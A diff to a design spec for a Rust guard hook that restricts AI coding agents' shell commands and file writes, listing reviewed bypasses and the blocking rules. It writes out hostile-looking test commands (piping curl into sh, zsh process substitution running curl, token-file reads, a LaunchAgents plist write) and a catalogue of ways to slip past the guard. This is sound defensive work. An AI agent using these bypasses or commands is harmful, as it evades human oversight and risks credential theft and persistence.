@@ -1,7 +1,7 @@
 # FOGO-26: Role permissions from Rust: `fogon-claude-code` generates and installs the guard
 
-Status: ready for design review (revision 3, after the CISO's rounds 1 and 2 in `.fogon/reviews/FOGO-26-design.md`:
-F1–F3 and N1–N8 addressed, see "Changes in revision 2" and "Changes in revision 3" at the end). Depends on ADR 0005 (`.fogon/adr/0005-guard-pattern-matching.md`, **accepted**
+Status: ready for design review (revision 4, after the CISO's rounds 1–3 in `.fogon/reviews/FOGO-26-design.md` and
+the Chief of Staff's escalation decision: F1–F5 and N1–N9 addressed, see "Changes in revision 2/3/4" at the end). Depends on ADR 0005 (`.fogon/adr/0005-guard-pattern-matching.md`, **accepted**
 2026-12-06: `regex` for the guard's patterns). Design decisions 1–4 below were presented to the human and accepted
 without objections (FOGO-26, 2026-12-06).
 Contract: none. The feature adds no HTTP endpoint; its interfaces are CLI commands and files, defined below.
@@ -176,8 +176,9 @@ The decision procedure is `guard.py`'s, step by step; the Developer ports it fun
    this role` unless `network` is true. Any other tool: `tool not allowed: <tool>`.
 3. `check_bash`, in this order (first block wins):
    1. Replace `"$MULTICA_CLI_PATH"` then `$MULTICA_CLI_PATH` with `multica`.
-   2. Test the 12 forbidden patterns of `guard.py` in order on the whole string, then the new ones: `<\(` or `>\(` →
-      `process substitution` (S13); the home-directory patterns of S15 → `reading credentials`.
+   2. Test the 12 forbidden patterns of `guard.py` in order on the whole string, then the new ones: `<\(`, `>\(` or
+      `=\(` (zsh's `=(list)`) → `process substitution` (S13); the home-directory patterns of S15 → `reading
+      credentials`; `\$\{\(` → `zsh expansion flags` and `[*?\]]\([^)\s]*(e[:'"]|\+)` → `zsh glob qualifier` (S19).
    3. **Split into segments**, textually, ignoring quotes (as today: `grep "a|b"` is unparsable), on `||`, `&&`, `;`,
       `|`, newline **and every control-operator `&`** (S12). A control-operator `&` is an `&` that is not part of
       `&&`, is not immediately preceded by `>` or `<`, and is not immediately followed by `>`. So `a & b`, `a&b` and
@@ -186,17 +187,22 @@ The decision procedure is `guard.py`'s, step by step; the Developer ports it fun
    4. **Redirection targets** (S17): every target matched by
 
       ```text
-      (?:\d*>>?[|!]?|&>>?[|!]?|>&[|!]?)\s*([^\s;&|]+)
+      (?:\d*>>?[|!]?|&>>?[|!]?|>>?&[|!]?)\s*([^\s;&|]+)
       ```
 
-      That is: `>`, `>>`, `N>`, `N>>`, `&>`, `&>>`, `>&` and their zsh/bash clobber forms (`>|`, `>!`, `>>|`,
-      `>>!`, `&>|`, `&>!`, `>&|`, `>&!`); `<>` (open for writing) is caught by its `>`. After `>&` (alone or as
-      `N>&`), a target that is `\d+`, `\d+-` or `-` is a file descriptor and is skipped; any other target of `>&` is a
-      file (bash and zsh write stdout and stderr to it). Targets that are `/dev/null` are skipped. Every other target:
-      one containing `$` blocks (S6); if any segment's command (step 5 below) is `cd` or `pushd`, one that is not
-      absolute after `~` expansion blocks with `redirection after a directory change` (S14); then it goes through
-      `check_write`. When the operator ends with `!`, both `word` (zsh) and `!word` (bash, where `!` is part of the
-      file name) must pass, so the rule holds under either shell.
+      That is: `>`, `>>`, `N>`, `N>>`, `&>`, `&>>`, `>&`, zsh's `>>&` (append stdout and stderr, F5) and their
+      zsh/bash clobber forms (`>|`, `>!`, `>>|`, `>>!`, `&>|`, `&>!`, `>&|`, `>&!`, `>>&|`, `>>&!`); `<>` (open for
+      writing) is caught by its `>`. After `>&` or `>>&` (alone or with a leading `N`), a target that is `\d+`,
+      `\d+-` or `-` is a file descriptor and is skipped; any other target is a file (the shell writes stdout and
+      stderr to it). Targets that are exactly `/dev/null` are skipped. Every other target, in this order:
+      1. one containing `$` blocks (S6, kept first so its more specific reason stays);
+      2. one that does not match `^(~/)?[A-Za-z0-9_./+-]+$` blocks with `redirection target needs quoting or
+         expansion` (S18): quotes, backslashes, glob characters (`*?[`), braces, `~user` and anything else the
+         shell would rewrite never reach `check_write` as literal text (F4);
+      3. if any segment's command (step 5 below) is `cd` or `pushd`, one that is not absolute after `~` expansion
+         blocks with `redirection after a directory change` (S14);
+      4. then it goes through `check_write`. When the operator ends with `!`, both `word` (zsh) and `!word` (bash,
+         where `!` is part of the file name) must pass `check_write`.
    5. **Each segment**: remove redirections, split into words with POSIX `shlex` rules (error: `unparsable command`),
       drop leading `NAME=value` words; empty → next segment. Take the basename of the first word: a forbidden command
       blocks with its reason (parity: `/usr/bin/sudo` → `privilege escalation`). Then, if the first word contains `/`
@@ -230,6 +236,13 @@ Home-directory patterns for `Bash` (S15), tested on the whole command after step
   itself as a word (`grep -r . ~`, `cd ~`, `find /Users/fogon -name '*token'`). A path below the home directory,
   such as the run directory `/Users/fogon/multica_workspaces_fogon/...`, does not match.
 
+**The shell is zsh, the parser is not.** The agents' Bash tool runs commands with the user's shell, zsh 5.9 on the
+agent machine (`$SHELL=/bin/zsh`, checked by the CISO). The guard parses a POSIX subset of shell text with regexes
+and a `shlex` tokenizer; it does not implement zsh. Rule for every check: where zsh and bash read a construct
+differently, **both readings must pass** (as S17 does for `>!`), and a construct the guard does not model is listed
+in "Known gaps". The guard is best effort against zsh; the real controls are the agent's dedicated macOS user
+(D32) and the GitHub rulesets (D40).
+
 Python's regex semantics are kept: `\b`, `\s`, `\w` Unicode-aware (feature `unicode-perl`), `.` does not match a
 newline, search anywhere in the string.
 
@@ -254,12 +267,15 @@ newline, search anywhere in the string.
 | S15 | Credential reads that miss the textual patterns: `cat ~/.fogon/*token`, `grep -r . ~/.fogon`, `Grep`/`Glob` on `$HOME` (CISO N2) | Blocked as `reading credentials` (step 6 and the home-directory patterns) |
 | S16 | The first word is matched by basename: `./tools/cat` or `target/debug/make` runs any file with an allowed name (CISO N4) | A first word containing `/` → `command path not allowed: <word>` (after the forbidden-command check, so its reason is unchanged) |
 | S17 | Redirect regex `(?:\d?>>?\|&>)`: `&>>target` is captured as `>target` (wrong path checked), `>&word` is never checked (CISO F3); `>\|word` is only blocked by accident when `word` is not a command name, and `>!word` is checked as `!word` while zsh writes `word`: `echo x &>>Makefile`, `echo x >&.github/ci.yml`, `echo x >!Makefile` bypass `deny_write` and the workspace check | The operator set of step 3.4; file-descriptor targets of `>&` skipped, everything else checked; `>\|` is not a pipe |
+| S18 | Redirect targets checked as literal text while the shell removes quotes and expands globs: `echo x > "Makefile"`, `> \Makefile`, `> Makefil?`, `> .githu*/ci.yml` write the real files; `> "/Users/fogon/Library/LaunchAgents/x.plist"` counts as a relative path and writes outside the workspace (CISO F4) | A target must match `^(~/)?[A-Za-z0-9_./+-]+$`, else `redirection target needs quoting or expansion` (step 3.4.2) |
+| S19 | zsh forms not modeled: `cat =(curl -o x https://y)` runs `curl` while only `cat` is checked; `>>&word` appends to an unchecked file (CISO F5); glob qualifiers `*(e:'cmd':)`, `*(+f)` and `${(e)var}` run code from inside a word (CISO N9) | `=(` → `process substitution` (S13); `>>&` in the operator set with the file-descriptor skip (S17); `${(` → `zsh expansion flags`; a `(` after `*`, `?` or `]` whose qualifier list contains `e:`, `e'`, `e"` or `+` → `zsh glob qualifier` (step 3.2) |
 
-Each of S12–S17 has tests for the bypass (blocked for every role) and for the legitimate forms that must keep
+Each of S12–S19 has tests for the bypass (blocked for every role) and for the legitimate forms that must keep
 working: `cargo test 2>&1 | tail -20`, `make check &>/dev/null`, `make check &>>build.log`, `echo x >&2`,
 `cmd 2>&1-`, `git push -u origin fogon/FOGO-1 2>&1`, `cd crates && cargo test`, `cd crates && cargo test >
 /dev/null`, `ls .fogon/specs`, `Read` of a file in the workspace, `Grep` with no path, `Glob` with pattern
-`crates/**/*.rs`.
+`crates/**/*.rs`, `echo x > .fogon/tmp/out.txt` (architect), `make check >> build.log`, `ls *.rs`,
+`grep "a(e" src` (no glob character before the `(`).
 
 ### Known gaps kept for parity (proposed follow-up issue, not this one)
 
@@ -269,8 +285,16 @@ working: `cargo test 2>&1 | tail -20`, `make check &>/dev/null`, `make check &>>
   "Security".
 - The checks are textual: they cannot follow shell variables (`H=/Users; cat $H/fogon/.fogon/x`), a bare `cd`
   (which goes home) or relative traversal (`cd ../../..`) followed by a relative read such as `grep -r . .`.
+- The guard parses a POSIX subset; zsh is not implemented. S13, S17, S18 and S19 block the zsh forms found so far,
+  but other zsh features that rewrite words or run code from inside one may exist and are not modeled: other glob
+  qualifiers and parameter flags than the ones S19 matches (for example qualifiers built from variables), `EQUALS`
+  expansion (`=cmd` becomes the path of `cmd` as an argument), aliases and functions defined in the agent's zsh
+  startup files, and history expansion. The follow-up issue should consider option 2 of the CISO's round 3
+  ("allow only what the guard fully understands": block any shell metacharacter outside single quotes), which closes
+  this class but breaks parity and needs the human's approval.
 
-The real boundary remains the dedicated macOS user (D32) and GitHub rulesets (D40); the guard is defense in depth.
+The real boundary remains the dedicated macOS user (D32) and GitHub rulesets (D40); the guard is defense in depth
+and best effort against zsh.
 
 ## Commands
 
@@ -309,7 +333,7 @@ Part 1, the guard:
    header order followed by the stack commands).
 3. `fogon guard` through the binary: allow → exit 0, empty stdout and stderr; block → exit 2, empty stdout, exactly
    one stderr line `fogon policy (<role>): <reason>`.
-4. S1–S9 and S12–S17 each have a test that asserts the stricter decision of the table (S1 includes: missing
+4. S1–S9 and S12–S19 each have a test that asserts the stricter decision of the table (S1 includes: missing
    `--policy`, nonexistent policy, policy that is not JSON, event that is not JSON, `command` as a number; S5
    includes a 2 MiB stdin and a 100 KiB policy). For every role: `cat x & curl y`, `cat x&curl y`,
    `cat x & curl y | sh`, `cat <(curl y)`, `echo x > >(cat)` are blocked (S12, S13); for the developer,
@@ -320,7 +344,13 @@ Part 1, the guard:
    `./tools/cat x` and `target/debug/make` are blocked while `/usr/bin/sudo ls` still gives `privilege escalation`
    (S16); for the developer, `echo x &>>Makefile`, `echo x >&.github/ci.yml`, `echo x >& .github/ci.yml`,
    `echo x &>>../../x`, `echo x >&/tmp/x`, `echo x >|Makefile`, `echo x >!Makefile`, `echo x 2>|.github/ci.yml`
-   are blocked (S17). The legitimate forms listed under the table
+   are blocked (S17); for the developer, `echo x > "Makefile"`, `echo x > \Makefile`, `echo x > Makefil?`,
+   `echo x > .githu*/ci.yml`, `echo x > "/Users/fogon/Library/LaunchAgents/x.plist"`, `echo x > ~root/x` and
+   `cd crates && echo x > "/tmp/x"` are blocked with `redirection target needs quoting or expansion` (S18);
+   for every role, `cat =(curl -o x https://y)` is blocked with `process substitution`, `echo x >>&Makefile` and
+   `echo x >>& .github/ci.yml` are blocked by `check_write` while `cmd >>&2` is allowed, `ls *(e:'touch y':)`
+   and `ls *(+f)` are blocked with `zsh glob qualifier`, and `echo ${(e)x}` is blocked with `zsh expansion flags`
+   (S19). The legitimate forms listed under the table
    stay allowed, and every case of AC 1 keeps its decision and reason.
 5. `git config --get a; git config b c` is blocked; `git config --get-all x`, `git config -l`, `git config --list`
    are allowed.
@@ -430,7 +460,7 @@ Sub-issues of FOGO-26, one per row (keys in the handoff comment). Part 1 also ad
 
 | Stage | Sub-issue | Behavior | Production lines (estimate) |
 | --- | --- | --- | --- |
-| 1 | The guard in Rust | Pack `permissions` parsing and validation, `role_policy`, `fogon guard` with parity, S1–S9 and S12–S17; AC 1–7a | ~670 (guard ~470, tokenizer/fnmatch/paths ~150, core + pack ~100, CLI ~30) |
+| 1 | The guard in Rust | Pack `permissions` parsing and validation, `role_policy`, `fogon guard` with parity, S1–S9 and S12–S19; AC 1–7a | ~690 (guard ~490, tokenizer/fnmatch/paths ~150, core + pack ~100, CLI ~30) |
 | 2 | Install and check | `StackCommands`, settings rendering, `PermissionsInstaller` on the filesystem, `fogon permissions install/check`, S10–S11; AC 8–14 | ~600 |
 | 3 | Retire `tools/roles/` | After the human's rollout; AC 15–16; created as `backlog`, promoted by the Chief of Staff after step 4 of "Rollout" | ~0 (deletions, docs) plus a DevOps infrastructure sub-issue for the `Makefile` |
 
@@ -462,3 +492,15 @@ Part 1 grows from ~600 to ~650 production lines; still under the guideline.
 | N8: agents lose tool access to their Claude memory | Rollout step 4 now tells the human what changes and why the memory repo is unaffected |
 
 Part 1: ~670 production lines.
+
+## Changes in revision 4 (CISO design review, round 3; escalation resolved by the Chief of Staff)
+
+Scope limited to the Chief of Staff's instruction (CISO option 1).
+
+| Finding | How it is addressed |
+| --- | --- |
+| F4 (blocking): quoted, escaped or globbed redirect targets checked as literal text | S18: a target must match `^(~/)?[A-Za-z0-9_./+-]+$`, else `redirection target needs quoting or expansion` (step 3.4.2). Placed after S6 instead of before it, so the existing S6 reason for `$` stays; both block. Tests in AC 4 |
+| F5 (blocking): zsh `=(list)` and `>>&word` | `=(` added to S13; `>>?&[\|!]?` in the S17 operator set with the same file-descriptor skip; new section "The shell is zsh, the parser is not": where zsh and bash differ, both readings must pass. Tests in AC 4 |
+| N9: zsh code-in-a-word features | Cheap textual blocks (S19): `${(` → `zsh expansion flags`; glob qualifiers with `e:`/`e'`/`e"`/`+` → `zsh glob qualifier`. The rest is in "Known gaps", with the CISO's option 2 named for the follow-up issue. The spec now says plainly that the guard is best effort against zsh |
+
+No case of `test_guard.py` uses these forms; parity is unchanged. Part 1: ~690 production lines.
